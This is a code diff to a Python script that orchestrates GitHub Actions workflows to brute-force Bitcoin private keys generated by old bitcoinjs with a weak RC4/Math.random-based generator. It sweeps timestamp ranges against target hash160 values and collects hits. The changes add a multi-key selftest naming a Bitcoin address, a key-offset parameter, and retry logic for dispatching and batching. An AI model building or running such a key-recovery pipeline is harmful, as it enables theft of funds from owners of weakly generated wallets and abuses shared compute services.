@@ -42,6 +42,13 @@ WSPAN = 5400000
 SELFTEST = dict(tag="Z0", base=1797075869888, span=1, d0min=78, d0max=78,
                 d1min=1546, d1max=1546, sr=2, sm=0,
                 target="f118e94d9963a5dd2cc4ff65d2f293e93df86af0")
+# Multi-key selftest (jsbn_multi.js, node 0.11.6 + real bitcoinjs 0.1.3):
+# one session, 4 ECKey() calls -> 4 consecutive RC4 segments.  p=1797080359096,
+# T0=1797080360285 (d0=1189), T1=1797080360300 (d1=15).  Key #2 (offset 33)
+# is 19xv6M1x4SifxyTkFM12m9jYsZ9rWPGp6Z / h160 62543409...
+SELFTEST2 = dict(tag="Z1", base=1797080359096, span=1, d0min=1189, d0max=1189,
+                 d1min=15, d1max=15, sr=2, sm=0, off=33,
+                 target="62543409778b61ce836d13e5f5f5f84e5796d3bb")
 
 # Ordered by probability density.  d0 = renderer start -> bitcoinjs eval
 # (page load, ~50-1000 ms); d1 = eval -> first getByte (auto-generate = ms,
@@ -96,6 +103,7 @@ def dispatch(start, count, stage):
         "rd0min": str(stage.get("d0min", 0)), "rd1min": str(stage.get("d1min", 0)),
         "rt1rel": "1",
         "rskiprand": str(stage["sr"]), "rskipmath": str(stage["sm"]),
+        "rsoff": str(stage.get("off", 0)),
         "rwin": str(stage.get("win", 1))}}
     return rc.api("/actions/workflows/scan.yml/dispatches", "POST", body)
 
@@ -152,15 +160,21 @@ def run_batch(stage, base, span):
     before = {r["id"] for r in rc.runs("queued") + rc.runs("in_progress") + rc.runs("completed")}
     sent = 0
     for (s0, cnt) in starts:
-        stt, d = dispatch(s0, cnt, stage)
-        if stt == "ERR":
-            rc.log("batch %s dispatch err start=%d: %s" % (tag, s0, d))
-        else:
-            sent += 1
+        for attempt in range(4):
+            stt, d = dispatch(s0, cnt, stage)
+            if stt != "ERR":
+                sent += 1
+                break
+            rc.log("batch %s dispatch err start=%d attempt=%d: %s" % (tag, s0, attempt, d))
+            time.sleep(5 + 5 * attempt)
         time.sleep(1.2)
     rc.log("batch %s dispatched %d/%d" % (tag, sent, nch))
+    if sent == 0:
+        rc.log("batch %s dispatched nothing; retrying later" % tag)
+        return False
 
     deadline = time.time() + 6.6 * 3600
+    t_start = time.time()
     mine = set()
     while time.time() < deadline:
         time.sleep(60)
@@ -173,12 +187,15 @@ def run_batch(stage, base, span):
         rc.log("batch %s: runs=%d pending=%d" % (tag, len(mine), len(pend)))
         if mine and not pend:
             break
+        if not mine and time.time() - t_start > 900:
+            rc.log("batch %s: no runs appeared after 15 min" % tag)
+            return False
 
     hits = 0
     for rid in mine:
         hits += rc.collect(rid, tag)
     rc.log("batch %s done hits=%d" % (tag, hits))
-    return True
+    return bool(mine)
 
 
 def main():
@@ -202,7 +219,14 @@ def main():
             if key in st["done"]:
                 off += span
                 continue
-            ok = run_batch(stage, off, span)
+            ok = False
+            for attempt in range(3):
+                ok = run_batch(stage, off, span)
+                if ok:
+                    break
+                rc.log("stage %s off=%d attempt %d failed; retry in 5 min"
+                       % (stage["tag"], off, attempt))
+                time.sleep(300)
             if not ok:
                 break
             st["done"].append(key)
